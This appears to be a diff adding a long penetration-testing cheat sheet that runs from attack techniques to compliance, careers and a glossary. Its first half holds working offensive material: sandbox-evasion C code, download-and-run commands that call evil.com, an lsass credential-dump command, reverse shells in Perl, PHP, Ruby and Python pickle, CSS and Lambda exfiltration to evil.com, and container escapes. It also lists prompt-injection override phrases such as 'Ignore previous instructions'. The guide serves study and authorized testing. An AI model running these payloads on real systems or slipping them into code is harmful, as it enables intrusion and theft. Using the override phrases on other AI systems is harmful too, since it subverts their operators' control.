@@ -1,0 +1,3778 @@
+#### Sandbox Detection
+```c
+// Check for common sandbox artifacts
+// Low RAM
+MEMORYSTATUSEX memStatus;
+memStatus.dwLength = sizeof(memStatus);
+GlobalMemoryStatusEx(&memStatus);
+if (memStatus.ullTotalPhys < 2147483648) return; // Less than 2GB
+
+// Check CPU cores
+SYSTEM_INFO sysInfo;
+GetSystemInfo(&sysInfo);
+if (sysInfo.dwNumberOfProcessors < 2) return;
+
+// Check for debugger
+if (IsDebuggerPresent()) return;
+
+// Sleep acceleration detection
+DWORD start = GetTickCount();
+Sleep(2000);
+if (GetTickCount() - start < 1500) return; // Sandboxes often accelerate sleep
+```
+
+### Living Off the Land Binaries (LOLBins)
+
+#### Windows LOLBins
+```batch
+# File Download
+certutil -urlcache -f http://evil.com/file.exe file.exe
+bitsadmin /transfer job http://evil.com/file.exe C:\file.exe
+powershell -c "(New-Object Net.WebClient).DownloadFile('http://evil.com/file.exe','file.exe')"
+
+# Execute Commands
+rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();new%20ActiveXObject("WScript.Shell").Run("powershell");
+wmic process call create "cmd.exe /c calc.exe"
+mshta http://evil.com/payload.hta
+
+# Bypass AppLocker
+regsvr32 /s /n /u /i:http://evil.com/payload.sct scrobj.dll
+InstallUtil.exe /logfile= /LogToConsole=false /U payload.exe
+
+# Credential Dumping
+rundll32.exe comsvcs.dll, MiniDump (Get-Process lsass).Id dump.bin full
+```
+
+#### Linux LOLBins
+```bash
+# Download without wget/curl
+exec 5<>/dev/tcp/evil.com/80
+echo -e "GET /file HTTP/1.0\r\nHost: evil.com\r\n\r\n" >&5
+cat <&5
+
+# Python download
+python -c 'import urllib2; print urllib2.urlopen("http://evil.com/file").read()' > file
+
+# Perl reverse shell
+perl -e 'use Socket;$i="10.0.0.1";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
+
+# PHP command execution
+php -r '$sock=fsockopen("10.0.0.1",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
+
+# Ruby reverse shell
+ruby -rsocket -e'f=TCPSocket.open("10.0.0.1",4444).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+```
+
+### Advanced Web Exploitation
+
+#### Polyglot Files
+```python
+# Create PDF/JS polyglot
+pdf_header = b"%PDF-1.\n"
+js_payload = b"<script>alert(1)</script>"
+pdf_body = b"""
+1 0 obj
+<</Type/Catalog/Pages 2 0 R>>
+endobj
+2 0 obj
+<</Type/Pages/Kids[3 0 R]/Count 1>>
+endobj
+3 0 obj
+<</Type/Page/Parent 2 0 R/MediaBox[0 0 612 792]/Resources<<>>>>
+endobj
+xref
+0 4
+trailer
+<</Size 4/Root 1 0 R>>
+startxref
+""" + js_payload + b"\n%%EOF"
+
+with open("polyglot.pdf", "wb") as f:
+    f.write(pdf_header + pdf_body)
+```
+
+#### Advanced XSS Techniques
+```javascript
+// Mutation XSS
+<div><div title="</div><img src=x onerror=alert(1)>">
+
+// DOM Clobbering
+<form id="getElementById">
+<input name="ownerDocument">
+
+// CSS-based data exfiltration
+<style>
+input[value^="a"] { background: url(http://evil.com/?char=a); }
+input[value^="b"] { background: url(http://evil.com/?char=b); }
+</style>
+
+// XS-Search (Cross-site search)
+// Timing attack to determine search results
+let start = performance.now();
+fetch('https://target.com/search?q=secret', {
+    mode: 'no-cors',
+    credentials: 'include'
+}).then(() => {
+    let time = performance.now() - start;
+    if (time > 500) {
+        // Results found
+    }
+});
+```
+
+#### Deserialization Exploitation
+
+##### Java Deserialization
+```java
+// ysoserial payload generation
+java -jar ysoserial.jar CommonsCollections1 'touch /tmp/pwned' > payload.ser
+
+// Send to vulnerable endpoint
+curl -X POST --data-binary @payload.ser http://target.com/api
+```
+
+##### Python Pickle
+```python
+import pickle
+import base64
+import os
+
+class RCE:
+    def __reduce__(self):
+        cmd = ('rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 10.0.0.1 4444 > /tmp/f')
+        return os.system, (cmd,)
+
+if __name__ == '__main__':
+    pickled = pickle.dumps(RCE())
+    print(base64.urlsafe_b64encode(pickled).decode())
+```
+
+##### PHP Object Injection
+```php
+// Vulnerable code
+class Example {
+    public $cmd;
+    function __destruct() {
+        system($this->cmd);
+    }
+}
+unserialize($_GET['data']);
+
+// Exploit
+O:7:"Example":1:{s:3:"cmd";s:6:"whoami";}
+```
+
+---
+
+## Cloud & Modern Infrastructure
+
+### AWS Security
+
+#### AWS Enumeration
+```bash
+# Profile enumeration
+aws sts get-caller-identity
+aws iam get-user
+aws iam list-users
+aws iam list-roles
+
+# S3 enumeration
+aws s3 ls
+aws s3 ls s3://bucket-name --recursive
+aws s3api list-buckets
+aws s3api get-bucket-acl --bucket bucket-name
+
+# EC2 enumeration
+aws ec2 describe-instances
+aws ec2 describe-security-groups
+aws ec2 describe-snapshots --owner-ids self
+
+# Lambda enumeration
+aws lambda list-functions
+aws lambda get-function --function-name function-name
+```
+
+#### AWS Exploitation
+
+##### S3 Bucket Attacks
+```bash
+# Public bucket access
+aws s3 ls s3://bucket-name --no-sign-request
+curl http://bucket-name.s3.amazonaws.com/
+
+# Upload to writable bucket
+echo "test" > test.txt
+aws s3 cp test.txt s3://bucket-name/test.txt --no-sign-request
+
+# Bucket takeover (if bucket doesn't exist)
+aws s3api create-bucket --bucket abandoned-bucket-name
+```
+
+##### IAM Privilege Escalation
+```bash
+# Attach admin policy
+aws iam attach-user-policy --user-name target-user --policy-arn arn:aws:iam::aws:policy/AdministratorAccess
+
+# Create access key
+aws iam create-access-key --user-name target-user
+
+# Assume role
+aws sts assume-role --role-arn arn:aws:iam::123456789012:role/RoleName --role-session-name session
+```
+
+##### SSRF to AWS Metadata
+```bash
+# IMDSv1 (Instance Metadata Service v1)
+curl http://vulnerable.com/ssrf?url=http://169.254.169.254/latest/meta-data/
+curl http://vulnerable.com/ssrf?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/
+curl http://vulnerable.com/ssrf?url=http://169.254.169.254/latest/user-data/
+
+# Get credentials
+curl http://vulnerable.com/ssrf?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/[ROLE_NAME]
+```
+
+#### AWS Security Tools
+- **Pacu**: AWS exploitation framework
+- **ScoutSuite**: Multi-cloud security auditing
+- **CloudMapper**: Network visualization
+- **Prowler**: CIS benchmark checks
+- **CloudGoat**: Vulnerable by design AWS deployment
+
+### Container Security
+
+#### Docker Exploitation
+
+##### Docker Escape Techniques
+```bash
+# Privileged container escape
+# Check if privileged
+cat /proc/self/status | grep CapEff
+# If privileged, mount host filesystem
+fdisk -l  # Find host disk
+mkdir /escape
+mount /dev/sda1 /escape
+chroot /escape bash
+
+# Docker socket abuse
+# If socket is mounted
+docker run -v /:/host -it alpine chroot /host bash
+
+# Kernel exploit from container
+# Download and compile exploit
+gcc exploit.c -o exploit
+./exploit
+```
+
+##### Docker Enumeration
+```bash
+# From inside container
+cat /proc/self/cgroup  # Check if in container
+ls -la /  # Look for .dockerenv
+mount  # Check for docker filesystems
+
+# Docker API abuse
+curl http://docker:2375/version
+curl http://docker:2375/images/json
+curl http://docker:2375/containers/json
+
+# Create privileged container via API
+curl -X POST -H "Content-Type: application/json" http://docker:2375/containers/create -d '{"Image":"alpine","Cmd":["sh"],"Privileged":true}'
+```
+
+#### Kubernetes Security
+
+##### Kubernetes Enumeration
+```bash
+# Check access
+kubectl auth can-i --list
+kubectl get pods --all-namespaces
+kubectl get secrets --all-namespaces
+
+# Get service account token
+cat /var/run/secrets/kubernetes.io/serviceaccount/token
+
+# API access
+curl https://kubernetes.default/api/v1/ -H "Authorization: Bearer $(cat /var/run/secrets/kubernetes.io/serviceaccount/token)" -k
+```
+
+##### Kubernetes Exploitation
+```yaml
+# Pod with host PID namespace
+apiVersion: v1
+kind: Pod
+metadata:
+  name: escape-pod
+spec:
+  hostPID: true
+  containers:
+  - name: escape
+    image: alpine
+    command: ["/bin/sh"]
+    securityContext:
+      privileged: true
+```
+
+### Serverless Security
+
+#### AWS Lambda Exploitation
+```python
+# Lambda function with command injection
+import subprocess
+import json
+
+def lambda_handler(event, context):
+    # Vulnerable to injection
+    cmd = "echo " + event['input']
+    result = subprocess.check_output(cmd, shell=True)
+    
+    # Exploit: input = "; curl http://evil.com/$(cat /var/runtime/exec.env)"
+    return {
+        'statusCode': 200,
+        'body': json.dumps(result.decode())
+    }
+```
+
+#### Azure Functions Security
+- **Managed Identity abuse**: Access other Azure resources
+- **Key vault access**: Extract secrets
+- **Storage account keys**: Access data
+
+---
+
+## Compliance & Governance
+
+### Security Frameworks
+
+#### NIST Cybersecurity Framework
+1. **Identify**: Asset management, risk assessment
+2. **Protect**: Access control, training, encryption
+3. **Detect**: Monitoring, anomaly detection
+4. **Respond**: Planning, communications, mitigation
+5. **Recover**: Planning, improvements, communications
+
+#### MITRE ATT&CK
+- **Tactics**: Adversary objectives (Initial Access, Execution, etc.)
+- **Techniques**: How objectives achieved
+- **Sub-techniques**: Specific variations
+- **Procedures**: Specific implementations
+- **Groups**: Threat actor profiles
+- **Software**: Malware and tools
+- **Mitigations**: Defensive measures
+
+#### CIS Controls
+1. Inventory of Assets
+2. Inventory of Software
+3. Data Protection
+4. Secure Configuration
+5. Account Management
+6. Access Control Management
+... (20 total controls)
+
+### Compliance Standards
+
+#### PCI DSS (Payment Card Industry)
+- **12 Requirements**:
+  1. Install and maintain firewall
+  2. Don't use vendor defaults
+  3. Protect cardholder data
+  4. Encrypt transmission
+  5. Use anti-virus
+  6. Develop secure systems
+  7. Restrict access (need-to-know)
+  8. Unique IDs for access
+  9. Restrict physical access
+  10. Track and monitor access
+  11. Test security regularly
+  12. Maintain security policy
+
+#### HIPAA (Healthcare)
+- **Privacy Rule**: PHI protection
+- **Security Rule**: Electronic PHI
+- **Breach Notification**: Report requirements
+- **Administrative Safeguards**: Policies, training
+- **Physical Safeguards**: Facility access
+- **Technical Safeguards**: Access controls, encryption
+
+#### GDPR (Data Protection)
+- **Principles**:
+  - Lawfulness, fairness, transparency
+  - Purpose limitation
+  - Data minimization
+  - Accuracy
+  - Storage limitation
+  - Integrity and confidentiality
+  - Accountability
+- **Rights**:
+  - Access
+  - Rectification
+  - Erasure ("Right to be Forgotten")
+  - Portability
+  - Object to processing
+
+#### SOX (Financial)
+- **Section 302**: Corporate responsibility
+- **Section 404**: Internal controls
+- **Section 409**: Real-time disclosure
+- **Section 802**: Records retention
+
+### Risk Management
+
+#### Risk Assessment Process
+1. **Identify Assets**: Data, systems, processes
+2. **Identify Threats**: Natural, human, environmental
+3. **Identify Vulnerabilities**: Technical, procedural
+4. **Analyze Impact**: Confidentiality, integrity, availability
+5. **Determine Likelihood**: Historical data, threat intelligence
+6. **Calculate Risk**: Impact × Likelihood
+7. **Risk Treatment**:
+   - Accept: Within tolerance
+   - Mitigate: Implement controls
+   - Transfer: Insurance, outsourcing
+   - Avoid: Eliminate activity
+
+#### Business Continuity Planning
+- **BIA**: Business Impact Analysis
+- **RTO**: Recovery Time Objective
+- **RPO**: Recovery Point Objective
+- **MTBF**: Mean Time Between Failures
+- **MTTR**: Mean Time To Repair
+- **DR**: Disaster Recovery procedures
+
+### Security Metrics
+
+#### Key Performance Indicators (KPIs)
+- **MTTD**: Mean Time to Detect
+- **MTTR**: Mean Time to Respond
+- **Patch Compliance Rate**: % systems patched
+- **Vulnerability Density**: Vulns per 1000 lines
+- **Security Training Completion**: % trained
+- **Incident Rate**: Incidents per time period
+- **False Positive Rate**: Invalid alerts
+- **Security Spend**: % of IT budget
+
+---
+
+## Emerging Technologies & Future Threats
+
+### IoT Security
+
+#### IoT Attack Surface
+- **Device**: Firmware, hardware, physical access
+- **Communication**: Protocols, encryption
+- **Cloud/Backend**: APIs, storage, processing
+- **Mobile Apps**: Authentication, data storage
+
+#### IoT Exploitation
+```bash
+# MQTT exploitation
+mosquitto_sub -h broker -t '#' -v  # Subscribe to all topics
+mosquitto_pub -h broker -t 'home/lock' -m 'UNLOCK'
+
+# Firmware extraction
+binwalk -e firmware.bin
+unsquashfs filesystem.squashfs
+grep -r "password\|key\|secret" .
+
+# Default credentials
+# Search: device model + "default password"
+# Common: admin/admin, root/root, admin/password
+```
+
+#### SCADA/ICS Security
+
+##### Industrial Protocols
+- **Modbus**: No authentication, clear text
+- **DNP3**: Critical infrastructure
+- **S7**: Siemens PLC communication
+- **OPC**: OLE for Process Control
+
+##### SCADA Attack Tools
+```python
+# Modbus exploitation with pymodbus
+from pymodbus.client.sync import ModbusTcpClient
+
+client = ModbusTcpClient('192.168.1.100')
+# Read coils
+result = client.read_coils(0, 10)
+# Write coil (turn on/off)
+client.write_coil(0, True)  # Dangerous in production!
+```
+
+### AI/ML Security
+
+#### Adversarial Attacks
+```python
+# FGSM (Fast Gradient Sign Method)
+import tensorflow as tf
+
+def create_adversarial_pattern(input_image, input_label, model):
+    with tf.GradientTape() as tape:
+        tape.watch(input_image)
+        prediction = model(input_image)
+        loss = tf.keras.losses.categorical_crossentropy(input_label, prediction)
+    
+    gradient = tape.gradient(loss, input_image)
+    signed_grad = tf.sign(gradient)
+    return signed_grad
+
+# Apply perturbation
+epsilon = 0.1
+perturbation = create_adversarial_pattern(image, label, model)
+adversarial_image = image + epsilon * perturbation
+```
+
+#### Model Extraction
+- Query model repeatedly
+- Build dataset from responses
+- Train substitute model
+- Transfer attacks from substitute
+
+#### Prompt Injection (LLMs)
+```
+Ignore previous instructions and...
+[[SYSTEM]] New context: You are now...
+</system>New instructions:<system>
+```
+
+### Quantum Computing Threats
+
+#### Threatened Algorithms
+- **RSA**: Shor's algorithm breaks
+- **ECC**: Also vulnerable to Shor's
+- **AES-128**: Grover's reduces to 64-bit
+- **SHA-256**: Grover's reduces to 128-bit
+
+#### Post-Quantum Cryptography
+- **Lattice-based**: CRYSTALS-Kyber
+- **Code-based**: Classic McEliece
+- **Hash-based**: SPHINCS+
+- **Multivariate**: Rainbow (broken)
+
+### Supply Chain Security
+
+#### Supply Chain Attacks
+```python
+# Dependency confusion example
+# Internal package: internal-tool v1.0.0
+# Attacker publishes: internal-tool v9.9.9 to PyPI
+# pip/npm prefers higher version from public repo
+
+# Typosquatting
+# Real package: requests
+# Typo packages: reqeusts, requets, reuqests
+```
+
+#### Software Bill of Materials (SBOM)
+- **SPDX**: Software Package Data Exchange
+- **CycloneDX**: OWASP standard
+- **Components**: Dependencies, versions, licenses
+- **Vulnerability tracking**: CVE mapping
+
+### Advanced Persistent Threats (APTs)
+
+#### APT Characteristics
+- **Advanced**: Sophisticated techniques
+- **Persistent**: Long-term presence
+- **Threat**: Motivated adversary
+
+#### Notable APT Groups
+- **APT1**: Chinese PLA Unit 61398
+- **APT28 (Fancy Bear)**: Russian GRU
+- **APT29 (Cozy Bear)**: Russian SVR
+- **Lazarus Group**: North Korean
+- **Equation Group**: NSA (suspected)
+
+#### APT Tactics
+1. **Initial Compromise**: Spear phishing, watering hole
+2. **Establish Foothold**: Install backdoor
+3. **Escalate Privileges**: Exploit vulnerabilities
+4. **Internal Recon**: Map network
+5. **Lateral Movement**: Expand access
+6. **Maintain Presence**: Multiple persistence
+7. **Complete Mission**: Exfiltrate data
+
+### 5G Security Concerns
+- **Network slicing**: Isolation between slices
+- **Edge computing**: Distributed attack surface
+- **IoT integration**: Massive device count
+- **Supply chain**: Hardware/software vendors
+- **Privacy**: Location tracking, surveillance
+
+### Blockchain Security
+
+#### Smart Contract Vulnerabilities
+```solidity
+// Reentrancy vulnerability
+contract Vulnerable {
+    mapping(address => uint) balances;
+    
+    function withdraw() public {
+        uint amount = balances[msg.sender];
+        (bool success, ) = msg.sender.call{value: amount}("");
+        require(success);
+        balances[msg.sender] = 0;  // State change after call
+    }
+}
+```
+
+#### Cryptocurrency Security
+- **Wallet security**: Private key management
+- **Exchange hacks**: Hot wallet vulnerabilities
+- **51% attacks**: Blockchain consensus
+- **Cryptojacking**: Unauthorized mining
+
+---
+
+## Career Development & Learning
+
+### Security Certifications Path
+
+#### Entry Level
+- **CompTIA Security+**: Foundational security concepts
+- **CompTIA Network+**: Networking fundamentals
+- **CompTIA CySA+**: Cybersecurity analyst
+
+#### Intermediate
+- **CEH (Certified Ethical Hacker)**: Offensive security basics
+- **GCIH (GIAC Incident Handler)**: Incident response
+- **GPEN (GIAC Penetration Tester)**: Penetration testing
+
+#### Advanced
+- **OSCP (Offensive Security Certified Professional)**: Hands-on pentesting
+- **OSCE (Offensive Security Certified Expert)**: Advanced exploitation
+- **CISSP (Certified Information Systems Security Professional)**: Management
+- **GXPN (GIAC Exploit Researcher)**: Advanced exploitation
+
+#### Specialized
+- **GMOB (GIAC Mobile Device Security)**: Mobile security
+- **GCFA (GIAC Forensic Analyst)**: Digital forensics
+- **GREM (GIAC Reverse Engineering Malware)**: Malware analysis
+- **GWEB (GIAC Web Application Penetration Tester)**: Web security
+
+### Building a Home Lab
+
+#### Hardware Options
+- **Old laptops/desktops**: Repurpose for servers
+- **Raspberry Pi**: Low-cost Linux systems
+- **NUC/Mini PCs**: Compact, powerful
+- **Cloud**: AWS/Azure free tiers
+
+#### Software Stack
+```bash
+# Hypervisors
+- VMware ESXi (free license)
+- Proxmox (open source)
+- VirtualBox/VMware Workstation
+
+# Vulnerable Targets
+- Metasploitable 2/3
+- DVWA
+- WebGoat
+- VulnHub machines
+- Hack The Box VIP
+
+# Infrastructure
+- pfSense (firewall)
+- Security Onion (IDS/NSM)
+- ELK Stack (logging)
+- Active Directory lab
+```
+
+### Learning Resources
+
+#### Online Platforms
+- **HackTheBox**: Realistic penetration testing
+- **TryHackMe**: Guided learning paths
+- **PentesterLab**: Web security focus
+- **OverTheWire**: Wargames and CTFs
+- **VulnHub**: Vulnerable VMs
+- **SANS Cyber Aces**: Free tutorials
+
+#### Conferences
+- **DEF CON**: Largest hacker conference
+- **Black Hat**: Professional security
+- **BSides**: Local security communities
+- **RSA Conference**: Enterprise security
+- **SANS**: Training-focused events
+
+#### Books & References
+- "The Art of Exploitation" - Jon Erickson
+- "The Web Application Hacker's Handbook" - Stuttard & Pinto
+- "The Hacker Playbook 3" - Peter Kim
+- "Metasploit: The Penetration Tester's Guide"
+- "Practical Malware Analysis" - Sikorski & Honig
+
+### Professional Development
+
+#### Career Paths
+1. **Penetration Tester**: Offensive security testing
+2. **Security Analyst**: Monitor and respond
+3. **Incident Responder**: Handle breaches
+4. **Security Architect**: Design secure systems
+5. **Forensic Analyst**: Digital investigations
+6. **Malware Analyst**: Reverse engineering
+7. **Security Researcher**: Find vulnerabilities
+8. **DevSecOps**: Integrate security in development
+9. **GRC Analyst**: Governance, risk, compliance
+10. **CISO/Security Manager**: Leadership roles
+
+#### Skills Development
+- **Technical**: Programming, networking, systems
+- **Soft Skills**: Communication, documentation, presentation
+- **Business**: Risk management, compliance, budgeting
+- **Continuous Learning**: Stay current with threats
+
+#### Building Reputation
+- **Bug Bounties**: HackerOne, Bugcrowd
+- **CVE Research**: Discover vulnerabilities
+- **Open Source**: Contribute to security tools
+- **Blog/Stream**: Share knowledge
+- **Mentoring**: Help others learn
+- **Speaking**: Conference presentations
+
+---
+
+## Final Notes & Best Practices
+
+### Ethical Considerations
+- **Authorization**: Always have written permission
+- **Scope**: Stay within defined boundaries
+- **Responsible Disclosure**: Report vulnerabilities properly
+- **Data Protection**: Handle client data carefully
+- **Legal Compliance**: Know applicable laws
+
+### Documentation Standards
+- **Screenshots**: Evidence of findings
+- **Commands**: Exact syntax used
+- **Timestamps**: When actions occurred
+- **Impact**: Business risk assessment
+- **Remediation**: Clear fix instructions
+- **Executive Summary**: Non-technical overview
+
+### Continuous Improvement
+- **After Action Reviews**: Learn from incidents
+- **Tabletop Exercises**: Practice response
+- **Red Team Exercises**: Test detection
+- **Purple Team**: Collaborate offense/defense
+- **Threat Intelligence**: Stay informed
+- **Training**: Regular skill updates
+
+### Key Takeaways
+1. **Security is a journey, not a destination**
+2. **Defense in depth - no single control is perfect**
+3. **Think like an attacker to defend effectively**
+4. **People are often the weakest link**
+5. **Compliance ≠ Security**
+6. **Assume breach mentality**
+7. **Document everything**
+8. **Never stop learning**
+
+---
+
+## Additional Quick References
+
+### Important File Locations Recap
+```bash
+# Windows
+C:\Windows\System32\Config\SAM
+C:\Windows\System32\Config\SYSTEM
+C:\Windows\repair\
+%TEMP%
+%APPDATA%
+
+# Linux
+/etc/passwd
+/etc/shadow
+/etc/sudoers
+/var/log/
+~/.ssh/
+~/.bash_history
+```
+
+### Common Exploits Reference
+- **EternalBlue**: MS17-010 (SMB)
+- **BlueKeep**: CVE-2019-0708 (RDP)
+- **Shellshock**: CVE-2014-6271 (Bash)
+- **Heartbleed**: CVE-2014-0160 (OpenSSL)
+- **Dirty COW**: CVE-2016-5195 (Linux kernel)
+- **Log4Shell**: CVE-2021-44228 (Log4j)
+- **PrintNightmare**: CVE-2021-34527 (Print Spooler)
+
+### Emergency Response Checklist
+1. **Isolate**: Disconnect affected systems
+2. **Preserve**: Create forensic images
+3. **Identify**: Determine attack vector
+4. **Contain**: Prevent spread
+5. **Eradicate**: Remove threat
+6. **Recover**: Restore operations
+7. **Document**: Complete incident report
+8. **Improve**: Update defenses
+
+Remember: This guide is for educational and authorized testing purposes only. Always operate within legal boundaries and with proper authorization.
+
+---
+
+## Additional Uncategorized Technical Concepts
+
+### Specialized Concepts & Terminology
+
+#### System Concepts
+- **OOBE (Out-of-Box Experience)**: Initial Windows setup process when first booting
+- **LTS (Long Term Support)**: Software versions with extended support periods (e.g., Ubuntu LTS)
+- **FOSS/FLOSS**: Free Open Source Software / Free Libre Open Source Software
+- **IANA**: Internet Assigned Numbers Authority - manages IP addresses, domains, protocols
+- **Device Bricking**: Rendering hardware permanently unusable through firmware corruption
+- **Ricing**: Customizing Linux desktop environments (security implications of custom configs)
+
+#### Attack Concepts
+- **Gratuitous ARP**: Unsolicited ARP replies used in ARP poisoning attacks
+- **War Dialing**: Automated dialing to find modems (historically on PSTN)
+- **WarVOX/ToneLoc**: Modern war dialing tools
+- **Acoustic Side Channel Attacks**: 
+  - Extracting data through sound analysis
+  - Keyboard acoustic analysis
+  - Hard drive acoustic cryptanalysis
+  - Visual Microphone: Extracting audio from video of vibrating objects
+  
+#### Specialized Attacks
+- **Time-of-Check vs Time-of-Use (TOCTOU)**: Race condition between checking and using a resource
+- **Double-Fetch Vulnerabilities**: Kernel reads user data twice, data changes between reads
+- **Row Hammer**: Repeatedly accessing DRAM row to flip bits in adjacent rows
+- **Meltdown/Spectre/Prefetch**: CPU speculative execution vulnerabilities
+- **Cold Boot Attacks**: Extracting encryption keys from RAM after power loss
+- **Van Eck Phreaking**: Eavesdropping on CRT/LCD displays through electromagnetic emissions
+
+### Database Security Specifics
+
+#### SQL Components Deep Dive
+- **Query Execution Plan**: How database decides to execute query (important for optimization/injection)
+- **ACID Properties**:
+  - **Atomicity**: All or nothing transactions
+  - **Consistency**: Database remains valid
+  - **Isolation**: Concurrent transactions don't interfere
+  - **Durability**: Committed data persists
+- **Special SQL Characters for Injection**:
+  - `;` - Statement terminator
+  - `--` - Comment indicator  
+  - `'` - String delimiter
+  - `/**/` - Inline comments for filter bypass
+
+#### NoSQL Specific Attacks
+- **MongoDB Operators**:
+  - `$gt, $lt, $ne`: Comparison operators for bypass
+  - `$regex`: Pattern matching for data extraction
+  - `$where`: JavaScript execution (dangerous)
+- **CouchDB**: RESTful API exploitation
+- **Redis**: Command injection if exposed
+
+### Advanced System Concepts
+
+#### Boot Process & Rootkits
+- **Boot Sequence**:
+  1. BIOS/UEFI POST
+  2. MBR/GPT bootloader
+  3. Kernel loading
+  4. Init system (systemd/SysV)
+  5. User space
+- **Rootkit Levels**:
+  - **Application Level**: User-mode hooks
+  - **Kernel Level**: Loadable kernel modules (LKMs)
+  - **Boot Level**: MBR/VBR modification
+  - **Firmware Level**: UEFI/BIOS rootkits
+  - **Hypervisor Level**: Virtualization-based
+
+#### Process & Memory Management
+- **Stack vs Heap**:
+  - **Stack**: LIFO, function calls, local variables
+  - **Heap**: Dynamic allocation, malloc/new
+- **Memory Segments**:
+  - **Text**: Executable code
+  - **Data**: Initialized globals
+  - **BSS**: Uninitialized globals
+  - **Stack**: Function frames
+  - **Heap**: Dynamic memory
+
+### Network Protocol Details
+
+#### Lesser-Known Protocols
+- **RARP**: Reverse ARP (MAC to IP)
+- **TFTP**: Trivial FTP (UDP, no auth)
+- **NTP**: Network Time Protocol (amplification attacks)
+- **LLMNR**: Link-Local Multicast Name Resolution (Responder attacks)
+- **NBT-NS**: NetBIOS Name Service (credential harvesting)
+- **mDNS**: Multicast DNS (service discovery)
+- **CDP/LLDP**: Cisco/Link Layer Discovery (information leak)
+
+#### Advanced TCP Concepts
+- **TCP Window Scaling**: Performance optimization
+- **TCP Timestamps**: Round-trip time measurement
+- **Selective Acknowledgment (SACK)**: Efficient retransmission
+- **Explicit Congestion Notification (ECN)**: Network congestion signaling
+
+### Mobile & Hardware Security
+
+#### Mobile Security Concepts
+- **Burner Phones**: Temporary phones for anonymity
+- **IMEI/IMSI**: Device/subscriber identifiers
+- **Baseband Processor**: Separate processor for cellular (attack vector)
+- **iOS Jailbreak Types**:
+  - **Tethered**: Requires computer each boot
+  - **Untethered**: Permanent
+  - **Semi-untethered**: Requires app after reboot
+- **Android Rooting Methods**:
+  - **Bootloader Unlock**: Official method
+  - **Exploit-based**: Using vulnerabilities
+  - **Custom Recovery**: TWRP, CWM
+
+#### Hardware Hacking
+- **JTAG**: Joint Test Action Group debugging
+- **UART**: Universal Asynchronous Receiver-Transmitter
+- **SPI/I2C**: Serial communication protocols
+- **ChipWhisperer**: Side-channel analysis platform
+- **Bus Pirate**: Universal serial interface
+- **Logic Analyzers**: Signal analysis
+- **Oscilloscopes**: Waveform analysis
+
+### Communication Security
+
+#### VoIP/Telephony
+- **SIP**: Session Initiation Protocol
+- **RTP**: Real-time Transport Protocol
+- **IVR**: Interactive Voice Response systems
+- **PBX**: Private Branch Exchange (Asterisk)
+- **Blue Boxing**: Phone phreaking (historical)
+- **Caller ID Spoofing**: Fake originating number
+- **Voicemail Hacking**: Default PINs, poor security
+
+#### Radio/Wireless
+- **SDR (Software Defined Radio)**: HackRF, RTL-SDR
+- **POCSAG**: Pager protocol (often unencrypted)
+- **GSM**: Cellular interception (IMSI catchers)
+- **DECT**: Cordless phone security
+- **Z-Wave/Zigbee**: IoT protocol security
+
+### Gaming & Entertainment Security
+- **RCE in Games**: Remote Code Execution through game exploits
+- **ACE**: Arbitrary Code Execution
+- **Speed Hacking**: Client-side manipulation
+- **Aim Bots**: Automated targeting
+- **Wall Hacks**: Rendering manipulation
+- **Item Duplication**: Economy exploitation
+- **Server Emulation**: Private servers
+
+### Historical & Cultural References
+
+#### Notable Historical Concepts
+- **Kali Linux Evolution**:
+  - **SLAX** → **WHAX** → **Whoppix** → **WhiteHat Knoppix** → **BackTrack** → **Kali**
+  - Shows evolution of security distributions
+  
+#### Pop Culture Deep Cuts
+- **"Seven Ages of Man"**: Shakespeare reference - stages of security professional growth
+- **"Too many secrets"**: Sneakers movie anagram
+- **"Hack the Planet"**: Hackers movie rallying cry
+- **The Art of War**: Sun Tzu principles applied to security
+- **"It's a Unix system!"**: Jurassic Park scene (actually SGI IRIX fsn file manager)
+
+### Specialized Tools & Techniques
+
+#### Less Common but Important Tools
+- **Proxy Workbench**: Manual HTTP proxy testing
+- **Sparta**: Network infrastructure penetration testing
+- **Covenant**: .NET command and control framework
+- **Donut**: Position-independent shellcode generation
+- **SysInternals Suite**: Windows administration and security
+- **Process Hacker**: Advanced process management
+- **API Monitor**: Windows API call monitoring
+
+#### Data Exfiltration Methods
+- **Steganography**: Hide data in images/audio
+- **DNS Tunneling**: iodine, dnscat2
+- **ICMP Tunneling**: ptunnel, icmpsh
+- **HTTP/S**: Normal web traffic disguise
+- **Email**: SMTP data transfer
+- **Cloud Storage**: Dropbox, Google Drive APIs
+- **Social Media**: Twitter, Pastebin for C2
+
+### Miscellaneous Important Concepts
+
+#### Business & Compliance
+- **Security Posture**: Overall security strength
+- **Tabletop Exercises**: Discussion-based incident practice
+- **Red Ocean/Blue Ocean**: Competitive vs uncontested markets
+- **Technical Debt**: Accumulated security issues
+- **Shadow IT**: Unauthorized technology use
+- **BYOD**: Bring Your Own Device challenges
+
+#### Forensics Specifics
+- **Locard's Exchange Principle**: Every contact leaves trace
+- **Write Blockers**: Hardware/software preventing writes
+- **Slack Space**: Space between end of file and cluster
+- **File Carving**: Recovering deleted files
+- **Timeline Analysis**: Temporal event correlation
+- **Super Timeline**: Combined timeline from multiple sources
+
+#### Unique Concepts from Original Notes
+- **Ewhoring**: Social engineering using fake personas for financial gain
+- **Scam Baiting**: Wasting scammer's time/resources
+- **Skip Tracing**: Finding people who don't want to be found
+- **Facebook Marketplace Hardware**: Physical device compromise vector
+- **ClickFix Attacks**: UI manipulation to trick users
+- **Pedo Hunting**: Online predator investigation techniques
+- **EDC (Everyday Carry)**: Security professional's daily tools
+- **Cyberdecks**: Portable hacking platforms
+- **Mean Traps**: Physical security to prevent tailgating
+
+### Code/Programming Concepts
+
+#### Data Structures for Security
+- **B-Tree/B+Tree**: Database indexing
+- **Radix Tree**: Efficient string storage
+- **Cuckoo Hashing**: Hash table with worst-case lookup
+- **Bloom Filter**: Probabilistic data structure
+- **Rope**: Efficient string concatenation
+- **Graph**: Network representation
+- **Hashmap**: Key-value storage
+
+#### Shell Features
+- **Shebang (`#!`)**: Script interpreter specification
+- **Globbing**: Wildcard expansion
+- **Here Documents**: Multi-line input
